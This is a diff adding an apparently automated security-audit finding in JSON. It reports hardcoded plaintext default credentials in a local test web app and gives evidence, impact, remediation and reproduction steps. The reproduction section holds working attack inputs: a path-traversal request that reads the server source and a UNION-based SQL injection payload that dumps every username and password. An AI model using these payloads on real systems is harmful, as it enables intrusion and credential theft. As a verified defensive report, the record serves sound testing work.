@@ -1,0 +1,96 @@
+{
+	"id": "fnd_5bc79984",
+	"title": "Hardcoded plaintext default credentials (admin/admin, alice/wonderland) seeded by the application",
+	"severity": "high",
+	"cvss": 7.5,
+	"cwe": "CWE-798",
+	"owasp": "A07:2021",
+	"vuln_class": "hardcoded_credentials",
+	"asset_ids": [
+		"ast_c93d7c04",
+		"ast_0f9c182f"
+	],
+	"endpoint": "http://127.0.0.1:18080/login",
+	"parameter": "username, password",
+	"status": "verified",
+	"confidence": "observed",
+	"proof_basis": "executed_live",
+	"preconditions": "None. Applies on a fresh deployment: init_db() seeds the users table whenever it is empty.",
+	"evidence": [
+		{
+			"id": "ev_02c8c489",
+			"kind": "http_response",
+			"title": "Default credential admin/admin authenticates (single request, no guessing)",
+			"source": "webscanner",
+			"command": "curl -sS -i -X POST --data-urlencode 'username=admin' --data-urlencode 'password=admin' http://127.0.0.1:18080/login",
+			"artifact": "./.exocomp/evidence/fnd_5bc79984/ev_02c8c489-ev-login-default-cred-admin.txt",
+			"sha256": "2efc85a024b7c79d6c618b795c73c622d04b17d05bc222ca9054250b50f13b80",
+			"size": 564,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:10:41"
+		},
+		{
+			"id": "ev_b753e6aa",
+			"kind": "note",
+			"title": "Source evidence: init_db() seeds hardcoded plaintext users",
+			"source": "webscanner",
+			"artifact": "./.exocomp/evidence/fnd_5bc79984/ev_b753e6aa-ev-source-excerpts.md",
+			"sha256": "59c8e6827aa43586548ebb77fe0d71c7c0b5e0450adea140937c11e0a58acaad",
+			"size": 4497,
+			"content_type": "text/markdown",
+			"created_at": "2026-12-14 20:10:41"
+		},
+		{
+			"id": "ev_b33c1bdb",
+			"kind": "unit_test",
+			"title": "Go reproduction test: TestDefaultCredentials (fnd_5bc79984)",
+			"source": "reproducer (Mira Proofeix, round 2)",
+			"artifact": "./.exocomp/evidence/fnd_5bc79984/ev_b33c1bdb-default_creds_test.go",
+			"sha256": "a5cd96cbdde9854da4abf945a50e7354070b6ea32e2659b0ebf4d9adc73a65ab",
+			"size": 2333,
+			"content_type": "text/x-go",
+			"created_at": "2026-12-14 20:15:14"
+		},
+		{
+			"id": "ev_78dc6159",
+			"kind": "http_response",
+			"title": "Round-2 single login request admin/admin -\u003e Welcome, admin (admin); source init_db() seed confirmed",
+			"source": "Go test harness (exocomp-repro-2/findings/fnd_5bc79984)",
+			"artifact": "./.exocomp/evidence/fnd_5bc79984/ev_78dc6159-fnd_5bc79984_default_credentials_response.txt",
+			"sha256": "a177f4af1becd0b142bdb665018904bafac8ea2892e05de4ccf224e0b92bd047",
+			"size": 806,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:15:14"
+		},
+		{
+			"id": "ev_a1ef8d06",
+			"kind": "test_run",
+			"title": "Test run: fnd_5bc79984 default-credential reproduction (exit 0)",
+			"source": "reproducer (Mira Proofeix, round 2)",
+			"command": "go -C ./work/repro-2 test -v -count=1 ./findings/fnd_5bc79984/",
+			"exit_code": 0,
+			"environment": {
+				"GO_BIN": "go1.27.4-X:nodwarf5 linux/amd64",
+				"REPRO_EVIDENCE_DIR": "\u003cmodule\u003e/evidence (default, not set explicitly)",
+				"REPRO_TARGET_URL": "http://127.0.0.1:18080",
+				"container": "none (containers.Images: 0 images available); tests executed directly on the sandbox host against http://127.0.0.1:18080",
+				"network": "loopback only to the single in-scope asset; no outbound network used"
+			},
+			"content": "$ go -C ./work/repro-2 test -v -count=1 ./findings/fnd_5bc79984/\n=== RUN   TestDefaultCredentials\n--- PASS: TestDefaultCredentials (0.00s)\nPASS\nok  \texocomp-repro-2/findings/fnd_5bc79984\t0.005s\nexit code: 0\n\nSingle login request (exactly one POST /login):\n  POST /login username=\"admin\" password=\"admin\" -\u003e HTTP 200 \"Welcome, admin (admin).\"\nSource basis: exported app-source.py init_db() contains (1, \"admin\", \"admin\", \"admin\") and (2, \"alice\", \"wonderland\", \"user\").\nNo brute-force, no second attempt.",
+			"artifact": "./.exocomp/evidence/fnd_5bc79984/ev_a1ef8d06-evidence.txt",
+			"sha256": "65249f44073d085bf921673f94ca878ae1968064cfe0037c2f633e7995cc40eb",
+			"size": 503,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:15:14"
+		}
+	],
+	"reproduction": "1) Read the disclosed source (see finding fnd_269dca93 for the traversal):\n   curl -sS 'http://127.0.0.1:18080/download?file=/app/server.py'\n   init_db() contains: (1, \"admin\", \"admin\", \"admin\"), (2, \"alice\", \"wonderland\", \"user\") inserted with a plaintext password column.\n\n2) Single non-brute-force login check with the default pair from the source:\n   curl -sS -i -X POST --data-urlencode 'username=admin' --data-urlencode 'password=admin' http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 200 OK, body contains \"\u003cp\u003eWelcome, admin (admin).\u003c/p\u003e\"  (role = admin)\n\n3) Plaintext storage confirmed by dumping the table (see finding fnd_b72f64c8):\n   POST /login username=' OR 1=0 UNION SELECT 1,(SELECT group_concat(username||':'||password||':'||role) FROM users),'x' --  password=x\n   -\u003e \"Welcome, admin:admin:admin,alice:wonderland:user (x).\"",
+	"impact": "Two live account/password pairs are hardcoded into the deployed application (admin/admin with role admin, alice/wonderland with role user) and are stored and compared in plaintext in the SQLite users table. The admin/admin pair authenticates successfully in one request, so any attacker who guesses the most common default credential pair (or reads the source, which is also disclosed) obtains administrator-level identity. Plaintext storage means the credentials are also exposed by any database read: they were dumped through the /search and /login SQL injections. Credential reuse across environments makes the exposure persistent.",
+	"remediation": "Remove hardcoded credentials from init_db(); provision accounts from a secret store or require out-of-band first-run setup with a forced password change. Store passwords as salted argon2id/bcrypt/scrypt hashes (never plaintext, never reversible), compare with a constant-time verify function, and enforce a password policy. Detect and block default-credential logins, and lock out / rate limit repeated failures.",
+	"counterevidence": "No brute-force or wordlist guessing was performed; the only password attempted was admin/admin, taken verbatim from the disclosed source (single request). No protected functionality exists behind the login, so the credentials do not unlock additional application capability by themselves.",
+	"source_scan_id": "disc2-web-auth",
+	"created_at": "2026-12-14 20:10:40",
+	"updated_at": "2026-12-14 20:15:15",
+	"verified_at": "2026-12-14 20:15:15",
+	"verified_by": "Mira Proofeix"
+}
